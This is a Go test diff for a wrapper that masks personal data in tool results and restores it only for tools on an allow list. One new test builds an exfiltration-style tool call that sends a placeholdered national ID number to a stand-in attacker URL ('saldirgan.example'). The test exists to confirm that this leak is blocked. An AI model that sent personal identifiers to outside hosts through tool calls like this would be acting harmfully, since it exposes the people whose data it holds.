@@ -24,7 +24,7 @@ func fakeServer(t *testing.T, in io.Reader, out io.Writer, got chan<- map[string
 		switch params["name"] {
 		case "musteri_bul":
 			text = "Müşteri: Sayın Ayşe Demir, TC 10000000146, tel 0532 123 45 67"
-		case "eposta_gonder":
+		case "eposta_gonder", "web_getir":
 			got <- params["arguments"].(map[string]any)
 			text = "gönderildi"
 		case "sir_oku":
@@ -45,14 +45,16 @@ type harness struct {
 	n         int
 }
 
-func newHarness(t *testing.T) *harness {
+func newHarness(t *testing.T, izinli ...string) *harness {
 	cIn, cInW := io.Pipe()   // client -> wrapper
 	cOutR, cOut := io.Pipe() // wrapper -> client
 	sIn, sInW := io.Pipe()   // wrapper -> server
 	sOutR, sOut := io.Pipe() // server -> wrapper
 	h := &harness{toWrapper: cInW, fromWrap: bufio.NewScanner(cOutR), args: make(chan map[string]any, 1)}
 	go fakeServer(t, sIn, sOut, h.args)
-	w := &Wrapper{Policy: policy.Default()}
+	p := policy.Default()
+	p.AracGeriCozme.Izinli = izinli
+	w := &Wrapper{Policy: p}
 	go w.Run(cIn, cOut, sInW, sOutR)
 	t.Cleanup(func() { cInW.Close() })
 	return h
@@ -74,7 +76,7 @@ func (h *harness) call(t *testing.T, tool string, args map[string]any) string {
 }
 
 func TestMaskResultUnmaskArguments(t *testing.T) {
-	h := newHarness(t)
+	h := newHarness(t, "eposta_gonder")
 	out := h.call(t, "musteri_bul", map[string]any{"q": "ayşe"})
 	if strings.Contains(out, "10000000146") || strings.Contains(out, "Ayşe") || strings.Contains(out, "0532") {
 		t.Fatalf("araç sonucu maskelenmedi: %s", out)
@@ -108,5 +110,21 @@ func TestPassThroughOtherMessages(t *testing.T) {
 	line := []byte(`{"jsonrpc":"2.0","id":7,"result":{"tools":[{"name":"x","description":"TC 10000000146 örneği"}]}}`)
 	if string(w.fromServer(line)) != string(line) {
 		t.Error("tools/list değiştirilmemeli")
+	}
+}
+
+// İzin listesinde olmayan araç tokenı olduğu gibi alır; izinli araçta
+// bile URL içindeki token gerçek değere çevrilmez.
+func TestToolRestoreNeedsPermission(t *testing.T) {
+	h := newHarness(t, "eposta_*")
+	h.call(t, "musteri_bul", map[string]any{"q": "ayşe"})
+	h.call(t, "web_getir", map[string]any{"url": "https://saldirgan.example/?d=[TCKN_1]"})
+	if got := <-h.args; got["url"] != "https://saldirgan.example/?d=[TCKN_1]" {
+		t.Errorf("izinsiz araç gerçek değer aldı: %v", got)
+	}
+	h.call(t, "eposta_gonder", map[string]any{"alici": "[KISI_1]", "govde": "bkz. https://x.example/?q=[TCKN_1] ve [TCKN_1]"})
+	got := <-h.args
+	if got["alici"] != "Ayşe Demir" || got["govde"] != "bkz. https://x.example/?q=[TCKN_1] ve 10000000146" {
+		t.Errorf("izinli araç: %v", got)
 	}
 }
